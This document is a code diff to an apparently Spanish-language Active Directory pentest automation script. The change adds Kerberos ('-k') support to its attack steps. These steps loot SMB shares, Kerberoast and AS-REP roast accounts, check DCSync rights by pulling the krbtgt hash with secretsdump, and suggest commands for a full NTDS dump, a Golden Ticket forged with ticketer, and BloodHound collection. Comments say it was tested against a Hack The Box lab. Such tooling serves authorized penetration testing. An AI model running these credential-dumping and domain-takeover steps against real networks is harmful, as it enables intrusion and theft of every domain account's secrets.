@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.29.0"
+__version__ = "2.29.1"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -4300,16 +4300,21 @@ def _loot_crack_cmds(rel, text):
     return cmds, tags
 
 
-def _smbclient_auth(user, secret="", is_hash=False, domain=""):
+def _smbclient_auth(user, secret="", is_hash=False, domain="", use_krb=False):
     """Args de auth para smbclient a partir de la credencial (o anónimo si no hay usuario). Con
-    hash NTLM usa --pw-nt-hash y solo la parte NT (nxc da LM:NT; smbclient quiere el NT)."""
+    hash NTLM usa --pw-nt-hash y solo la parte NT (nxc da LM:NT; smbclient quiere el NT).
+    `use_krb`: la credencial solo autenticó por Kerberos (NTLM restringido en el DC, ver
+    _kerberos_fallback) — Samba smbclient soporta Kerberos con '-k' usando la MISMA
+    '-U user%pass' (pide su propio TGT internamente con el krb5.conf ya escrito por
+    maybe_setup_krb5, igual que nxc con '-k'; no hace falta un 'kinit' aparte)."""
     if not user:
         return ["-N"]
     up = f"{domain}\\{user}" if domain else user
+    krb = ["-k"] if use_krb else []
     if is_hash:
         nt = (secret or "").split(":")[-1]
-        return ["-U", f"{up}%{nt}", "--pw-nt-hash"]
-    return ["-U", f"{up}%{secret or ''}"]
+        return ["-U", f"{up}%{nt}", "--pw-nt-hash"] + krb
+    return ["-U", f"{up}%{secret or ''}"] + krb
 
 
 def _loot_share(res, ip, share, auth, base, cred_label=""):
@@ -14978,7 +14983,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # share legible (los shares post-foothold suelen esconder el mejor botín). smbclient
             # con la misma identidad que nxc validó (hash → --pw-nt-hash).
             if LOOT and readable:
-                _loot_auth = _smbclient_auth(u, secret, is_hash, domain)
+                _loot_auth = _smbclient_auth(u, secret, is_hash, domain, use_krb=use_krb)
                 for share in readable:
                     _loot_share(res, ip, share, _loot_auth, base, cred_label=u)
             # nxc content-spider: SOLO con --no-loot (si no, el botín ya lee dentro → duplicado).
@@ -15125,8 +15130,9 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         _da_txt = (f"AD (cred {u}): DCSync viable — «{u}» es miembro de '{grp}' → volcar TODOS "
                                    "los hashes del dominio (krbtgt incluido) sin depender de una ACE directa")
                         if _add_once(res, "critica", _da_txt, "DCSync viable", seen):
-                            _da_auth = (f"-hashes :{_sec_url} {domain or 'DOMINIO'}/{shlex.quote(u)}@{ip}" if is_hash
-                                        else f"{domain or 'DOMINIO'}/{shlex.quote(u)}:{_sec_url}@{ip}")
+                            _da_krb = "-k " if use_krb else ""
+                            _da_auth = (f"-hashes :{_sec_url} {_da_krb}{domain or 'DOMINIO'}/{shlex.quote(u)}@{ip}" if is_hash
+                                        else f"{_da_krb}{domain or 'DOMINIO'}/{shlex.quote(u)}:{_sec_url}@{ip}")
                             _attach_cmd(res, _da_txt, [
                                 f"impacket-secretsdump -just-dc {_da_auth}   # DCSync por membresía de '{grp}' "
                                 "confirmada arriba: vuelca el NTDS entero (añade '-just-dc-user krbtgt' para solo "
@@ -15819,7 +15825,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             getuserspns = _impacket_suggest_bin("GetUserSPNs")
             kerb_outfile = str(base / "kerb.txt") if base else "kerb.txt"
             if domain:
-                k_auth = ["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []
+                # use_krb (NTLM restringido en el DC, ver _kerberos_fallback): sin '-k' aquí, GetUserSPNs
+                # negocia NTLM por defecto y falla con 'NTLM negotiation failed' — n=0, SIN tocar la
+                # rama de skew, así que se reportaba en silencio como "sin SPNs" (falso negativo real,
+                # visto en vivo contra HTB Voleur). Con '-k', GetUserSPNs pide su propio TGT con la
+                # MISMA contraseña (igual que nxc/-k), sin depender de un 'kinit' aparte.
+                k_auth = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
                 k_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
                 rc, out = _run_capture_retry(
                     [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile],
@@ -15830,6 +15841,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 _kpart = " (POSIBLEMENTE INCOMPLETO — GetUserSPNs superó el timeout de 90s; relánzalo a mano)" if rc is None else ""
                 k_shown = (f"{getuserspns} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
                            + ("-hashes *** " if is_hash else "")
+                           + ("-k " if use_krb else "")
                            + f"-request -dc-ip {ip} -outputfile {kerb_outfile}")
                 _step(res, k_shown, n > 0 and rc is not None, mask(out),
                       note="Kerberoast (cuentas con SPN): TGS para TODAS las cuentas con SPN del dominio — "
@@ -15859,7 +15871,8 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             getnpusers = _impacket_suggest_bin("GetNPUsers")
             asrep_outfile = str(base / "asrep.txt") if base else "asrep.txt"
             if domain:
-                g_auth = ["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []
+                # Mismo arreglo (y mismo falso negativo real, visto en vivo) que GetUserSPNs arriba.
+                g_auth = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
                 g_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
                 rc, out = _run_capture_retry(
                     [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile],
@@ -15868,6 +15881,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 _gpart = " (POSIBLEMENTE INCOMPLETO — GetNPUsers superó el timeout de 90s; relánzalo a mano)" if rc is None else ""
                 g_shown = (f"{getnpusers} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
                            + ("-hashes *** " if is_hash else "")
+                           + ("-k " if use_krb else "")
                            + f"-request -dc-ip {ip} -outputfile {asrep_outfile}")
                 _step(res, g_shown, n > 0 and rc is not None, mask(out),
                       note="AS-REP (cuentas sin preauth): consulta LDAP directa por TODAS las roasteables del "
@@ -16187,8 +16201,9 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             if domain:
                 dom_dn = ",".join(f"DC={p}" for p in domain.split("."))
                 dacl_hs = "-hashes *** " if is_hash else ""
+                dacl_krb = "-k " if use_krb else ""
                 res["next"].append(
-                    f"{_impacket_suggest_bin('dacledit')} -target 'Domain Admins' {dacl_hs}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
+                    f"{_impacket_suggest_bin('dacledit')} -target 'Domain Admins' {dacl_hs}{dacl_krb}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
                     f"-dc-ip {ip}   # ACL de 'Domain Admins' — repite cambiando -target por "
                     f"'{dom_dn}' (raíz del dominio), 'krbtgt' y 'CN=AdminSDHolder,CN=System,{dom_dn}' — busca "
                     "GenericAll/WriteDACL/WriteOwner/GenericWrite/AllExtendedRights en un trustee que no sea "
@@ -16224,10 +16239,14 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 # de DCSync REVENTABA antes de conectar (fallo silencioso: parecía "sin DCSync" por
                 # argumento malformado, no por acceso denegado). Se paddea con el LM vacío igual que
                 # GetUserSPNs/GetNPUsers (ver _LM_HASH_EMPTY arriba).
-                auth_s = ["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []
+                # use_krb (NTLM restringido en el DC): mismo arreglo que GetUserSPNs/GetNPUsers arriba —
+                # sin '-k' aquí secretsdump negocia NTLM y falla, y el DCSync-check se reportaba en
+                # silencio como "sin derechos" (falso negativo) en vez de "no se pudo comprobar".
+                auth_s = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
                 real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{ip}"
                 shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
                 shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
+                shown_krb = "-k " if use_krb else ""
                 rc, out = _run_capture_retry(
                     [secretsdump] + auth_s + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
                     timeout=90, quiet=True)
@@ -16237,7 +16256,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 # operador en Kali: el paso que de verdad se ejecutó usa el binario correcto
                 # (impacket-secretsdump, ahí resuelto), pero el texto mostrado/sugerido decía
                 # siempre "secretsdump.py", un nombre que ese Kali no tiene instalado así.
-                _step(res, f"{secretsdump} {shown_hs}-just-dc-user krbtgt -target-ip {ip} {shown_target}",
+                _step(res, f"{secretsdump} {shown_hs}{shown_krb}-just-dc-user krbtgt -target-ip {ip} {shown_target}",
                       bool(krbtgt_hash), mask(out),
                       note="DCSync: ¿tiene esta credencial derechos de replicación (DS-Replication-Get-Changes"
                            "[-All])? Solo se pide el hash de krbtgt (no el NTDS completo) para confirmar el "
@@ -16249,13 +16268,13 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         f"{krbtgt_hash}. Es la llave maestra del dominio → Golden Ticket (forja tickets "
                         "para CUALQUIER usuario) o volcado COMPLETO de NTDS (paso MANUAL)"))
                     res["next"].append(
-                        f"{secretsdump} {shown_hs}-just-dc {shown_target}   # DCSync confirmado arriba: "
+                        f"{secretsdump} {shown_hs}{shown_krb}-just-dc {shown_target}   # DCSync confirmado arriba: "
                         "vuelca TODO NTDS (paso MANUAL de alto impacto, no se encadena solo)")
                     # P7-A (operator-asked): el Golden Ticket es una cadena MANUAL completa — forjar →
                     # usar — con el hash de krbtgt YA puesto. Antes solo se nombraba 'ticketer.py' sin el
                     # comando entero; faltaban el SID del dominio (cómo sacarlo) y el paso de USAR el ticket.
                     res["next"].append(
-                        f"impacket-lookupsid {shown_target}   # saca el SID del dominio (1ª línea: "
+                        f"impacket-lookupsid {shown_krb}{shown_target}   # saca el SID del dominio (1ª línea: "
                         "'[*] Domain SID is: S-1-5-21-…') — ticketer lo necesita para forjar el ticket")
                     res["next"].append(
                         f"impacket-ticketer -nthash {krbtgt_hash} -domain-sid DOMAIN_SID -domain {domain} "
@@ -16330,7 +16349,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # Con UNA credencial de dominio válida, el siguiente paso de oro es BloodHound
             # (rutas de ataque a Domain Admin). Credencial REAL rellenada ('shown_sec' respeta
             # --hide-secrets): antes salía un '-p PASS' literal que no autenticaba (bug en vivo).
-            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
+            res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec}{kb} --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
             # ldeep: volcado LDAP OFFLINE de un tiro (users/groups/deleg/gpo/trusts/adcs → ~40 JSON) sin
             # neo4j — alternativa/complemento a BloodHound para labs sin GUI o para grep rápido (idea de linWinPwn).
             _dom = domain or "DOMINIO"
@@ -21615,6 +21634,11 @@ def selftest():
     assert _smbclient_auth("svc", "P@ss", domain="CORP") == ["-U", "CORP\\svc%P@ss"]
     assert _smbclient_auth("adm", "aad3b435b51404eeaad3b435b51404ee:" + "de" * 16, is_hash=True) \
         == ["-U", "adm%" + "de" * 16, "--pw-nt-hash"]
+    # _smbclient_auth use_krb=True: mismo '-U user%pass', con '-k' añadido (NTLM restringido en el
+    # DC, ver _kerberos_fallback — sin esto el looteo fallaba en silencio, "0 ficheros" en vez de error).
+    assert _smbclient_auth("svc", "P@ss", use_krb=True) == ["-U", "svc%P@ss", "-k"]
+    assert _smbclient_auth("adm", "aad3b435b51404eeaad3b435b51404ee:" + "de" * 16, is_hash=True, use_krb=True) \
+        == ["-U", "adm%" + "de" * 16, "--pw-nt-hash", "-k"]
     # _loot_hivalue_hint / _LOOT_HIVALUE_NAME_RE: ficheros de alto valor por NOMBRE (binarios que el
     # grep de texto no vería) + su receta de cracking.
     assert "KeePass" in _loot_hivalue_hint("Backups\\secrets.kdbx")
